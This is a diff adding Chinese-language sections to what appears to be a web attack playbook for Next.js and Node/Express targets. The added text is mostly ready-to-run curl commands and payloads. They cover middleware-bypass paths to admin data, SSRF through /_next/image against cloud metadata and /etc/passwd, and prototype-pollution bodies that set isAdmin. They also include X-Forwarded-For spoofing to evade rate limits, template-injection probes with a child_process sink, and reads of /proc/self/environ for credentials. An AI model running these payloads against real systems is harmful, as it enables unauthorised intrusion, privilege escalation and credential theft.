@@ -138,6 +138,61 @@ for p in $(cut -f2 api.tsv | sort -u); do for m in GET POST PUT PATCH; do
 done; done | tee oracle.txt
 ```
 
+### 补充：hunt-nextjs 的可执行细节
+
+**Next.js 的契约比普通 SPA 更好拿：构建 id + `/_next/data/` 直接把服务端 props 当 JSON 送出来**
+
+```bash
+BUILD_ID=$(curl -s "https://<TARGET>/" | grep -Eo '"buildId":"\K[^"]+'); echo "$BUILD_ID"
+curl -sI "https://<TARGET>/" | grep -i 'x-powered-by\|x-nextjs'
+curl -s "https://<TARGET>/_next/static/chunks/framework-*.js" | grep -Eo '"next":"[^"]+"'     # 版本 → 对 CVE
+# 预渲染 JSON（SSG/ISR 的 props 全在里面）
+curl -s "https://<TARGET>/_next/data/$BUILD_ID/profile.json"
+for ID in 1 2 3 100 1000; do curl -s "https://<TARGET>/_next/data/$BUILD_ID/users/$ID.json" | head -3; done
+# __NEXT_DATA__ 里的 props（页面级就带服务端字段）
+curl -s "https://<TARGET>/dashboard" | python3 -c "import sys,re,json;m=re.search(r'<script id=\"__NEXT_DATA__\"[^>]*>(.*?)</script>',sys.stdin.read(),re.S);print(json.dumps(json.loads(m.group(1)).get('props',{}),indent=2) if m else 'not found')"
+# NEXT_PUBLIC_* 全部烘进客户端包
+curl -s "https://<TARGET>/_next/static/chunks/pages/_app.js" | grep -oE "NEXT_PUBLIC_[A-Z_]+['\"]?\s*[:=]\s*['\"]?[^'\"& ]+"
+```
+
+- **middleware 的 matcher 常排除静态路径**，于是 `/_next/data/`、`/_next/static/` 成了绕过面（同一份数据换个前缀就免鉴权）：`/admin/dashboard` 200 之后，再试 `/_next/data/<ID>/admin/dashboard.json`、`/_next/static/../admin/dashboard`、`/%5Fnext/data/<ID>/admin/users.json`、`/_next/data/<ID>/..%2Fadmin%2Fusers.json`。
+- **`/_next/image?url=&w=&q=` 是 SSRF 面**：先打 `http://169.254.169.254/latest/meta-data/`、`file:///etc/passwd`、`http://127.0.0.1:6379/`；判据必须靠 **OOB 唯一子域回调**（Interactsh/Collaborator），返回 200 或一张错误图都不算（那是 optimizer 的常规拒绝）。
+- **Server Actions** 的 action id 在 HTML/bundle 里（`"action":"<hex>"`、`$$ACTION_`、`createActionURL`）；用 `Next-Action: <id>` + multipart 直接调，看无会话时是否仍执行业务写操作。
+- **ISR 缓存投毒**要先证明「进了缓存键并被别的客户端读到」：唯一 marker + 干净 URL 重取 + 看 `x-nextjs-cache`/`age`；`/api/revalidate?secret=` 这类按需重验证端点也顺手试一遍。
+- dev-only 端点（`/__nextjs_original-stack-frame`、`/__nextjs_launch-editor`）在**生产返回 404 是正常**，别当成"被过滤"；只有误跑 `next dev` 时才是有价值的读文件面。
+- sourcemap 猜测路径：`/_next/static/chunks/pages/index.js.map`、`/_next/static/chunks/main.js.map`。
+
+### 补充：hunt-nodejs 的可执行细节
+
+**Node/Express 指纹与「依赖清单」这一层产出（对 CVE 最快的入口）**
+
+```bash
+curl -sI "https://<TARGET>/" | grep -i 'x-powered-by\|express'
+curl -s "https://<TARGET>/package.json"; curl -s "https://<TARGET>/package-lock.json"
+curl -s "https://<TARGET>/node_modules/.package-lock.json"
+curl -s "https://<TARGET>/nonexistent-xyz" | grep -i 'node\|express\|cannot GET'   # 错误栈带 .js 路径 = Node
+```
+
+`package-lock.json` 拿到的是**精确版本树**，比 grep bundle 更准；配上 `x-powered-by` 就能定 Express 版本。
+
+**原型污染（原语）与其确认方式**
+
+```bash
+curl -s -X POST "https://<TARGET>/api/merge" -H 'Content-Type: application/json' -d '{"__proto__":{"polluted":"yes"}}'
+curl -s -X POST "https://<TARGET>/api/settings" -H 'Content-Type: application/json' -d '{"constructor":{"prototype":{"isAdmin":true}}}'
+curl -s "https://<TARGET>/api/search?__proto__[polluted]=yes&query=test"          # qs 风格
+curl -s "https://<TARGET>/api/data?constructor[prototype][admin]=1"
+curl -s "https://<TARGET>/api/me" | grep -i 'polluted\|isAdmin'                   # 后续请求回显被污染键才算成立
+```
+
+到 RCE 的三个 sink（细节归 `ssti` / `deserialization-java` 那一侧）：`child_process` 的 `shell`/`NODE_OPTIONS` 污染、lodash `sourceURL`（CVE-2021-23337）、EJS `outputFunctionName`。**污染本身只是原语**，没有 gadget 不作 Critical。
+
+**Express `trust proxy` 被打开时 `X-Forwarded-For` 就是身份**：`app.set('trust proxy', true)` 且未校验 → `X-Forwarded-For: 127.0.0.1` 打管理面、轮换 `1.2.3.N` 绕 IP 限速（判据：轮换后 429 消失，关掉轮换 429 重现）。
+
+**模板引擎在合约里的痕迹**：`/api/render`、`/api/template`、`/api/convert`、`/api/exec`、`/api/ping`、`/api/scan` 这类端点出现在接口清单里就顺手测 `<%= 7*7 %>`（EJS，回 49 即成）、Pug `- var x = root.process`、Handlebars 的构造链；`process.mainModule.require("child_process")` 是通用取值。
+
+**文件面**：`?path=/proc/self/environ`、`/proc/self/cmdline`、`/proc/self/cwd`（Node 应用里这些常直接可读，env 里有 DB/对象存储凭据）；Express `res.sendFile`/`require(userPath)` 的穿越归 `lfi-rfi-deep`。
+
 ## 四、升级路径
 
 | 拿到什么 | 下一步 | 交给谁 |
